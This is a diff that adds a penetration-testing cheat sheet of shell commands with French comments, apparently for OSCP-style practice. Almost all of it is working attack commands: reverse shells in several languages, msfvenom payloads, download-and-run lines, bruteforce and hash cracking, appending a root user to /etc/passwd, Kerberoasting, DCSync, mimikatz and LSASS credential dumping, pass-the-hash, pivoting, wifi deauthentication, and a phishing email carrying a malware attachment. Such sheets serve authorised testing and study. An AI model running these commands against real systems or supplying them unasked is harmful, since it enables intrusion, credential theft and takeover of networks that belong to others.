@@ -1,0 +1,424 @@
+# ============================================================================
+# RECONNAISSANCE RESEAU
+# ============================================================================
+sudo nmap --top-ports 50 10.10.10.0/24 --open -Pn -oA nmap_hostdiscovery # decouverte hotes top 50 ports
+sudo nmap -sn 192.168.1.0/24 -oA nmap_pingsweep # ping sweep decouverte reseau
+sudo nmap -sV -sC -O -p- -vv -oA fulltcp 10.10.10.1 # scan TCP complet avec version et scripts
+sudo nmap -sU -sV -sC -p- -vv -oA fulludp 10.10.10.1 # scan UDP complet
+nmap -p- --script vuln -vv -oA vulnscan 10.10.10.1 # scan de vulnerabilites nmap
+sudo netdiscover -r 192.168.1.0/24 # decouverte reseau avec netdiscover
+arp-scan -l # scan ARP du reseau local
+autorecon -vv 10.10.10.1 # scan automatique complet avec autorecon
+masscan -p1-65535 10.10.10.1 --rate=1000 -oG masscan.txt # scan de ports ultra rapide
+
+# ============================================================================
+# ENUMERATION SMB / NETBIOS
+# ============================================================================
+nmap -p 139,445 --script=smb-enum-shares.nse,smb-enum-users.nse 10.10.10.1 # enum SMB avec nmap
+nmap -p 139,445 --script=/usr/share/nmap/scripts/smb* 10.10.10.1 # tous les scripts SMB nmap
+enum4linux -a 10.10.10.1 # enumeration SMB/NetBIOS complete
+crackmapexec smb 10.10.10.1 -u '' -p '' --shares # lister partages SMB anonyme
+crackmapexec smb 10.10.10.1 -u 'user' -p 'password' --shares # lister partages avec creds
+smbclient -L 10.10.10.1 -U ""%"" # lister partages SMB
+smbclient //10.10.10.1/share -U ""%"" # connexion partage SMB
+smbget -R smb://10.10.10.1/share # telecharger tout le partage SMB
+smbmap -H 10.10.10.1 # mapper partages SMB et permissions
+nbtscan 10.10.10.1 # scan NetBIOS
+rpcclient -U "" 10.10.10.1 # connexion RPC anonyme
+
+# ============================================================================
+# ENUMERATION SMTP
+# ============================================================================
+nmap -p25 --script smtp-enum-users 10.10.10.1 # enumerer utilisateurs SMTP
+nmap -p25 --script smtp-commands 10.10.10.1 # enumerer commandes SMTP
+nmap -p25 --script *smtp* 10.10.10.1 # tous les scripts SMTP nmap
+sendEmail -t victim@domain.com -f attacker@domain.com -s 10.10.10.1 -u "Subject" -a malware.exe # envoyer email avec piece jointe
+
+# ============================================================================
+# ENUMERATION RPC / NFS
+# ============================================================================
+nmap -p 111 --script=nfs-ls,nfs-statfs,nfs-showmount 10.10.10.1 # enumerer partages NFS
+showmount -e 10.10.10.1 # lister exports NFS
+mount -t nfs 10.10.10.1:/share /mnt/nfs # monter partage NFS
+
+# ============================================================================
+# ENUMERATION WEB
+# ============================================================================
+nikto -host http://10.10.10.1 -output nikto.txt # scan vulnerabilites web nikto
+whatweb http://10.10.10.1 # identifier technologies web
+wappalyzer http://10.10.10.1 # detection stack web
+curl -v -X OPTIONS http://10.10.10.1 # verifier methodes HTTP dangereuses
+dirb http://10.10.10.1 /usr/share/dirb/wordlists/big.txt -o dirb.txt # enumeration repertoires dirb
+gobuster dir -w /usr/share/wordlists/dirb/common.txt -u http://10.10.10.1 -o gobuster.txt # enumeration repertoires gobuster
+gobuster dir -w /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt -u http://10.10.10.1 -x php,txt,html # gobuster avec extensions
+feroxbuster -u http://10.10.10.1 -w /usr/share/wordlists/dirb/common.txt # enumeration web feroxbuster
+ffuf -u http://10.10.10.1/FUZZ -w /usr/share/wordlists/dirb/common.txt -o ffuf.txt # fuzzing web rapide ffuf
+ffuf -u http://10.10.10.1 -H "Host: FUZZ.domain.com" -w subdomains.txt # fuzzing vhosts ffuf
+dirsearch -u http://10.10.10.1 -e php,html,txt,bak # enumeration dirsearch
+wpscan --url http://10.10.10.1 # scan WordPress
+wpscan --url http://10.10.10.1 --enumerate u # enumerer utilisateurs WordPress
+wpscan --url http://10.10.10.1 --usernames admin --passwords /usr/share/wordlists/rockyou.txt # bruteforce WordPress
+
+# ============================================================================
+# SCREENSHOTS WEB
+# ============================================================================
+eyewitness -f urls.txt --web # screenshots de pages web
+cutycapt --url=http://10.10.10.1 --out=screenshot.png # screenshot page web
+
+# ============================================================================
+# INJECTION SQL
+# ============================================================================
+sqlmap -u "http://10.10.10.1/page?id=1" --batch # detection SQLi automatique
+sqlmap -u "http://10.10.10.1/page?id=1" --dbs # lister bases de donnees
+sqlmap -u "http://10.10.10.1/page?id=1" -D database --tables # lister tables
+sqlmap -u "http://10.10.10.1/page?id=1" -D database -T users --columns # lister colonnes
+sqlmap -u "http://10.10.10.1/page?id=1" -D database -T users --dump # dumper table
+sqlmap -r request.txt --batch # SQLi depuis requete Burp
+sqlmap -u "http://10.10.10.1/page?id=1" --os-shell # obtenir shell via SQLi
+
+# ============================================================================
+# BRUTEFORCE
+# ============================================================================
+hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ftp://10.10.10.1 # bruteforce FTP
+hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.1 # bruteforce SSH
+hydra -l admin -P /usr/share/wordlists/rockyou.txt rdp://10.10.10.1 # bruteforce RDP
+hydra -l admin -P passwords.txt 10.10.10.1 http-post-form "/login:user=^USER^&pass=^PASS^:Invalid" # bruteforce HTTP POST
+medusa -h 10.10.10.1 -u admin -P wordlist.txt -M ssh # bruteforce medusa
+cewl http://10.10.10.1 -w wordlist.txt # generer wordlist depuis site web
+crunch 8 8 -t pass@@@@ -o wordlist.txt # generer wordlist personnalisee
+
+# ============================================================================
+# CRACKING DE HASH
+# ============================================================================
+john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt # crack hash avec john
+john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash.txt # crack MD5
+john --show hash.txt # afficher passwords crackes
+hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt # crack MD5 hashcat
+hashcat -m 1000 -a 0 ntlm.txt /usr/share/wordlists/rockyou.txt # crack NTLM hashcat
+hashcat -m 1800 -a 0 shadow.txt /usr/share/wordlists/rockyou.txt # crack SHA512 Linux
+hashcat -m 13100 -a 0 kerberoast.txt /usr/share/wordlists/rockyou.txt # crack Kerberoast
+hashcat -m 18200 -a 0 asrep.txt /usr/share/wordlists/rockyou.txt # crack AS-REP hash
+hashcat --show hash.txt # afficher resultats hashcat
+hash-identifier # identifier type de hash
+haiti "5f4dcc3b5aa765d61d8327deb882cf99" # identifier hash avec haiti
+
+# ============================================================================
+# SHELLS & REVERSE SHELLS
+# ============================================================================
+nc -lvnp 4444 # listener netcat
+rlwrap nc -lvnp 4444 # listener netcat avec historique
+nc -e /bin/bash 10.10.10.1 4444 # reverse shell netcat
+bash -i >& /dev/tcp/10.10.10.1/4444 0>&1 # reverse shell bash
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.10.10.1",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/bash","-i"])' # reverse shell python
+php -r '$sock=fsockopen("10.10.10.1",4444);exec("/bin/bash -i <&3 >&3 2>&3");' # reverse shell PHP
+ruby -rsocket -e'f=TCPSocket.open("10.10.10.1",4444).to_i;exec sprintf("/bin/bash -i <&%d >&%d 2>&%d",f,f,f)' # reverse shell ruby
+perl -e 'use Socket;$i="10.10.10.1";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/bash -i");' # reverse shell perl
+powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('10.10.10.1',4444);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()" # reverse shell PowerShell
+
+# ============================================================================
+# UPGRADE SHELL
+# ============================================================================
+python3 -c "import pty;pty.spawn('/bin/bash')" # upgrade shell vers PTY
+python -c "import pty;pty.spawn('/bin/bash')" # upgrade shell python2
+script /dev/null -c bash # upgrade shell avec script
+export TERM=xterm # fixer variable TERM
+stty raw -echo; fg # shell interactif complet apres Ctrl+Z
+stty rows 40 columns 150 # ajuster taille terminal
+
+# ============================================================================
+# MSFVENOM PAYLOADS
+# ============================================================================
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f elf -o shell.elf # payload Linux reverse shell
+msfvenom -p linux/x86/shell_reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f elf -o shell32.elf # payload Linux 32bit
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f exe -o shell.exe # payload Windows reverse shell
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f exe -o meterpreter.exe # payload Meterpreter
+msfvenom -p php/reverse_php LHOST=10.10.10.1 LPORT=4444 -o shell.php # webshell PHP
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f war -o shell.war # payload WAR pour Tomcat
+msfvenom -p windows/shell_reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f asp -o shell.asp # payload ASP
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f aspx -o shell.aspx # payload ASPX
+
+# ============================================================================
+# TRANSFERT DE FICHIERS
+# ============================================================================
+python3 -m http.server 8000 # serveur HTTP simple
+python2 -m SimpleHTTPServer 8000 # serveur HTTP python2
+php -S 0.0.0.0:8000 # serveur PHP
+ruby -run -e httpd . -p 8000 # serveur Ruby
+updog -p 8000 # serveur HTTP avec upload
+wget http://10.10.10.1:8000/file.txt # telecharger fichier wget
+curl http://10.10.10.1:8000/file.txt -o file.txt # telecharger fichier curl
+scp file.txt user@10.10.10.1:/tmp/ # transfert SCP
+rsync -avz file.txt user@10.10.10.1:/tmp/ # transfert rsync
+nc -lvnp 4444 > file.txt # recevoir fichier netcat
+nc 10.10.10.1 4444 < file.txt # envoyer fichier netcat
+certutil -urlcache -f http://10.10.10.1/shell.exe shell.exe # telecharger fichier Windows certutil
+powershell -c "Invoke-WebRequest -Uri 'http://10.10.10.1/file.exe' -OutFile 'file.exe'" # telecharger PowerShell
+powershell -c "(New-Object Net.WebClient).DownloadFile('http://10.10.10.1/file.exe','file.exe')" # telecharger PowerShell webclient
+impacket-smbserver share /tmp # serveur SMB impacket
+copy \\10.10.10.1\share\file.exe . # copier depuis SMB Windows
+copy file.exe \\10.10.10.1\share\ # copier vers SMB Windows
+
+# ============================================================================
+# PRIVILEGE ESCALATION LINUX
+# ============================================================================
+sudo -l # verifier privileges sudo
+cat /etc/passwd # lister utilisateurs
+cat /etc/shadow # hashes mots de passe si lisible
+cat /etc/crontab # taches cron systeme
+crontab -l # taches cron utilisateur
+ls -la /etc/cron* # repertoires cron
+find / -perm -4000 2>/dev/null # trouver binaires SUID
+find / -perm -2000 2>/dev/null # trouver binaires SGID
+find / -writable -type d 2>/dev/null # repertoires avec droits ecriture
+find / -writable -type f 2>/dev/null # fichiers avec droits ecriture
+getcap -r / 2>/dev/null # verifier capabilities
+ps aux # lister processus
+netstat -tulpn # ports en ecoute
+ss -tulpn # alternative netstat
+cat /etc/fstab # points de montage
+mount # montages actifs
+lsmod # modules kernel charges
+uname -a # version kernel
+cat /etc/*release* # version OS
+dpkg -l # paquets installes Debian
+rpm -qa # paquets installes RedHat
+./linpeas.sh # enumeration automatique linpeas
+./lse.sh -l 2 -i # enumeration linux-smart-enumeration
+./pspy64 # surveiller processus sans root
+
+# ============================================================================
+# PRIVILEGE ESCALATION LINUX - EXPLOITATION
+# ============================================================================
+echo "root2:$(openssl passwd password):0:0:root:/root:/bin/bash" >> /etc/passwd # ajouter utilisateur root
+cp /bin/bash /tmp/rootbash; chmod +xs /tmp/rootbash; /tmp/rootbash -p # copier bash SUID
+gcc -o exploit exploit.c # compiler exploit C
+./exploit # executer exploit
+
+# ============================================================================
+# PRIVILEGE ESCALATION WINDOWS
+# ============================================================================
+whoami /all # infos utilisateur complet
+net user # lister utilisateurs
+net user administrator # infos admin
+net localgroup administrators # membres groupe admin
+systeminfo # infos systeme
+hostname # nom machine
+ipconfig /all # config reseau
+netstat -ano # connexions reseau
+tasklist /svc # processus et services
+schtasks /query /fo LIST /v # taches planifiees
+reg query HKLM /f password /t REG_SZ /s # chercher passwords registre
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" # autologon credentials
+cmdkey /list # credentials sauvegardees
+dir /s *pass* == *cred* == *vnc* == *.config* # chercher fichiers sensibles
+findstr /si password *.txt *.ini *.config *.xml # chercher passwords dans fichiers
+wmic qfe get Caption,Description,HotFixID,InstalledOn # patches installes
+accesschk.exe -uwcqv "Authenticated Users" * /accepteula # verifier permissions services
+accesschk.exe -uwcqv "Everyone" * /accepteula # permissions Everyone
+sc query # lister services
+sc qc servicename # config service
+icacls "C:\Program Files" # verifier permissions dossiers
+winPEASx64.exe # enumeration automatique winpeas
+.\SharpUp.exe # enumeration SharpUp
+.\Seatbelt.exe -group=all # enumeration Seatbelt
+.\PowerUp.ps1; Invoke-AllChecks # enumeration PowerUp
+
+# ============================================================================
+# ACTIVE DIRECTORY - ENUMERATION
+# ============================================================================
+net user /domain # utilisateurs domaine
+net group /domain # groupes domaine
+net group "Domain Admins" /domain # membres Domain Admins
+net group "Enterprise Admins" /domain # membres Enterprise Admins
+nltest /dclist:domain.local # lister DCs
+nslookup -type=SRV _ldap._tcp.dc._msdcs.domain.local # trouver DC via DNS
+bloodhound-python -d domain.local -u user -p password -ns 10.10.10.1 -c all # collecte BloodHound
+ldapsearch -x -H ldap://10.10.10.1 -b "dc=domain,dc=local" # enumeration LDAP anonyme
+ldapdomaindump -u "DOMAIN\\user" -p password 10.10.10.1 # dump LDAP complet
+Get-ADUser -Filter * -Properties * | Select SamAccountName,Description # enumerer users AD PowerShell
+Get-ADGroup -Filter * | Select Name # enumerer groupes AD
+Get-ADComputer -Filter * | Select Name # enumerer machines AD
+Get-ADDomainController -Filter * # enumerer DCs
+
+# ============================================================================
+# ACTIVE DIRECTORY - ATTAQUES
+# ============================================================================
+impacket-GetNPUsers -dc-ip 10.10.10.1 domain.local/ -usersfile users.txt -format hashcat # AS-REP Roasting
+impacket-GetUserSPNs -dc-ip 10.10.10.1 domain.local/user:password -request # Kerberoasting
+impacket-secretsdump domain.local/admin:password@10.10.10.1 # dump secrets AD
+impacket-secretsdump -just-dc domain.local/admin:password@10.10.10.1 # DCSync attack
+impacket-psexec domain.local/admin:password@10.10.10.1 # shell PsExec
+impacket-wmiexec domain.local/admin:password@10.10.10.1 # shell WMI
+impacket-smbexec domain.local/admin:password@10.10.10.1 # shell SMB
+impacket-atexec domain.local/admin:password@10.10.10.1 "whoami" # exec via AT
+evil-winrm -i 10.10.10.1 -u admin -p password # shell WinRM
+evil-winrm -i 10.10.10.1 -u admin -H ntlmhash # pass-the-hash WinRM
+crackmapexec smb 10.10.10.1 -u user -p password --sam # dump SAM
+crackmapexec smb 10.10.10.1 -u user -H hash -x "whoami" # pass-the-hash avec exec
+crackmapexec smb 10.10.10.1 -u user -p password --lsa # dump LSA secrets
+kerbrute userenum -d domain.local --dc 10.10.10.1 users.txt # enum users Kerberos
+kerbrute passwordspray -d domain.local --dc 10.10.10.1 users.txt 'Password123' # password spray
+responder -I eth0 # capture LLMNR/NBT-NS/MDNS
+ntlmrelayx.py -tf targets.txt -smb2support # relais NTLM
+petitpotam.py 10.10.10.2 10.10.10.1 # PetitPotam coercion
+printerbug.py domain.local/user:password@10.10.10.1 10.10.10.2 # PrinterBug coercion
+
+# ============================================================================
+# MIMIKATZ
+# ============================================================================
+mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit # dump credentials
+mimikatz.exe "lsadump::sam" exit # dump SAM local
+mimikatz.exe "lsadump::dcsync /user:Administrator" exit # DCSync
+mimikatz.exe "sekurlsa::pth /user:admin /domain:domain.local /ntlm:hash /run:cmd.exe" exit # pass-the-hash
+mimikatz.exe "kerberos::golden /user:Administrator /domain:domain.local /sid:S-1-5-21-... /krbtgt:hash /ptt" exit # Golden Ticket
+mimikatz.exe "kerberos::silver /user:Administrator /domain:domain.local /sid:S-1-5-21-... /target:server.domain.local /service:cifs /rc4:hash /ptt" exit # Silver Ticket
+
+# ============================================================================
+# LATERAL MOVEMENT
+# ============================================================================
+runas /netonly /user:DOMAIN\user cmd.exe # runas autre utilisateur
+psexec.exe \\target -u DOMAIN\admin -p password cmd.exe # PsExec Sysinternals
+Enter-PSSession -ComputerName target -Credential $creds # PSSession PowerShell
+Invoke-Command -ComputerName target -ScriptBlock {whoami} -Credential $creds # exec distant PowerShell
+wmic /node:target /user:admin /password:password process call create "cmd.exe /c whoami" # WMI exec
+schtasks /create /tn task /tr "cmd.exe /c whoami" /sc once /st 00:00 /s target /u admin /p password # tache planifiee distante
+
+# ============================================================================
+# PIVOTING & TUNNELING
+# ============================================================================
+ssh -N -L 8080:127.0.0.1:80 user@10.10.10.1 # port forwarding local SSH
+ssh -N -R 8080:127.0.0.1:80 user@10.10.10.1 # port forwarding distant SSH
+ssh -N -D 1080 user@10.10.10.1 # SOCKS proxy SSH
+ssh -J user@hop1 user@target # SSH via jump host
+chisel server -p 8080 --reverse # serveur chisel
+chisel client 10.10.10.1:8080 R:socks # client chisel SOCKS
+chisel client 10.10.10.1:8080 R:8080:127.0.0.1:80 # client chisel port forward
+socat tcp-listen:8080,fork tcp:10.10.10.1:80 # port forward socat
+netsh interface portproxy add v4tov4 listenport=8080 listenaddress=0.0.0.0 connectport=80 connectaddress=10.10.10.1 # port forward Windows netsh
+netsh interface portproxy show v4tov4 # lister forwards netsh
+plink.exe user@10.10.10.1 -R 8080:127.0.0.1:80 # port forward plink
+sshuttle -r user@10.10.10.1 10.10.10.0/24 # tunnel reseau sshuttle
+proxychains nmap -sT 10.10.10.1 # scan via proxy
+proxychains curl http://10.10.10.1 # requete via proxy
+
+# ============================================================================
+# POST-EXPLOITATION
+# ============================================================================
+procdump.exe -accepteula -ma lsass.exe lsass.dmp # dump LSASS avec procdump
+comsvcs.dll dump: rundll32.exe C:\windows\System32\comsvcs.dll, MiniDump 624 lsass.dmp full # dump LSASS via comsvcs
+pypykatz lsa minidump lsass.dmp # analyser dump LSASS hors ligne
+SharpDPAPI.exe triage # dump DPAPI credentials
+SharpChrome.exe logins # dump Chrome passwords
+lazagne.exe all # dump tous les passwords
+reg save HKLM\SAM sam.save # sauvegarder SAM
+reg save HKLM\SYSTEM system.save # sauvegarder SYSTEM
+impacket-secretsdump -sam sam.save -system system.save LOCAL # extraire hashes de backup
+
+# ============================================================================
+# FORENSICS & ANALYSE
+# ============================================================================
+volatility -f memory.raw imageinfo # identifier profil memoire
+volatility -f memory.raw --profile=Win10x64 pslist # lister processus
+volatility -f memory.raw --profile=Win10x64 pstree # arbre processus
+volatility -f memory.raw --profile=Win10x64 netscan # connexions reseau
+volatility -f memory.raw --profile=Win10x64 hashdump # extraire hashes
+volatility -f memory.raw --profile=Win10x64 filescan # scanner fichiers
+volatility -f memory.raw --profile=Win10x64 dumpfiles -Q 0x... -D output/ # extraire fichier
+binwalk firmware.bin # analyser firmware
+binwalk -e firmware.bin # extraire contenu firmware
+strings -n 8 fichier.exe | grep -i password # chercher passwords dans binaire
+file fichier.bin # identifier type fichier
+xxd fichier.bin | head -50 # hex dump
+exiftool image.jpg # extraire metadonnees
+
+# ============================================================================
+# STEGANOGRAPHIE
+# ============================================================================
+steghide extract -sf image.jpg # extraire donnees cachees
+steghide embed -cf image.jpg -ef secret.txt # cacher donnees
+stegseek image.jpg /usr/share/wordlists/rockyou.txt # bruteforce steghide
+zsteg image.png # detection stego PNG
+stegsolve # outil GUI stego
+
+# ============================================================================
+# RECOVERY
+# ============================================================================
+foremost -i disk.img -o output/ # recuperation fichiers supprimes
+photorec disk.img # recovery photorec
+testdisk disk.img # recovery testdisk
+scalpel -c scalpel.conf -o output disk.img # recovery scalpel
+
+# ============================================================================
+# WIRELESS
+# ============================================================================
+airmon-ng start wlan0 # mode monitor
+airodump-ng wlan0mon # scanner reseaux wifi
+airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon # capturer reseau specifique
+aireplay-ng -0 10 -a AA:BB:CC:DD:EE:FF wlan0mon # deauth attack
+aircrack-ng -w /usr/share/wordlists/rockyou.txt capture.cap # crack WPA
+wifite # attaque wifi automatique
+
+# ============================================================================
+# CRYPTO & ENCODING
+# ============================================================================
+echo "texte" | base64 # encoder base64
+echo "dGV4dGU=" | base64 -d # decoder base64
+echo -n "texte" | md5sum # hash MD5
+echo -n "texte" | sha256sum # hash SHA256
+openssl enc -aes-256-cbc -salt -in fichier.txt -out fichier.enc # chiffrer AES
+openssl enc -aes-256-cbc -d -in fichier.enc -out fichier.txt # dechiffrer AES
+gpg -c fichier.txt # chiffrer GPG symetrique
+gpg -d fichier.txt.gpg # dechiffrer GPG
+
+# ============================================================================
+# OSINT
+# ============================================================================
+theHarvester -d example.com -b google # collecter emails et sous-domaines
+amass enum -d example.com # enumeration sous-domaines avancee
+subfinder -d example.com # trouver sous-domaines
+assetfinder example.com # decouverte assets
+whois example.com # informations WHOIS
+dig axfr @ns.example.com example.com # tentative transfert zone
+dnsrecon -d example.com -t std # reconnaissance DNS
+dnsenum example.com # enumeration DNS complete
+curl -s "https://crt.sh/?q=%.example.com&output=json" | jq -r ".[].name_value" | sort -u # certificats SSL
+shodan search "hostname:example.com" # recherche Shodan
+censys search "example.com" # recherche Censys
+
+# ============================================================================
+# EXPLOITATION TOOLS
+# ============================================================================
+searchsploit apache 2.4 # chercher exploits exploit-db
+searchsploit -m 12345 # copier exploit localement
+searchsploit -x 12345 # voir exploit
+msfconsole # lancer Metasploit
+msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST 10.10.10.1; set LPORT 4444; run" # handler Metasploit one-liner
+nuclei -u http://10.10.10.1 # scan vulns nuclei
+nuclei -u http://10.10.10.1 -t cves/ # scan CVE nuclei
+
+# ============================================================================
+# CAPTURE RESEAU
+# ============================================================================
+tcpdump -i eth0 -w capture.pcap # capturer trafic
+tcpdump -i eth0 port 80 # capturer trafic port 80
+tcpdump -i eth0 host 10.10.10.1 # capturer trafic hote specifique
+wireshark capture.pcap # analyser capture Wireshark
+tshark -r capture.pcap -Y "http" # filtrer HTTP dans capture
+tshark -r capture.pcap -Y "tcp.port==445" # filtrer SMB
+
+# ============================================================================
+# CONTAINER & CLOUD
+# ============================================================================
+docker ps # lister containers
+docker exec -it container_id /bin/bash # shell dans container
+docker images # lister images
+docker inspect container_id # infos container
+kubectl get pods # lister pods Kubernetes
+kubectl exec -it pod_name -- /bin/bash # shell dans pod
+aws configure # configurer AWS CLI
+aws s3 ls # lister buckets S3
+aws s3 ls s3://bucket-name # lister contenu bucket
+az login # login Azure CLI
+az vm list # lister VMs Azure
+gcloud auth login # login GCP
+gcloud compute instances list # lister instances GCP
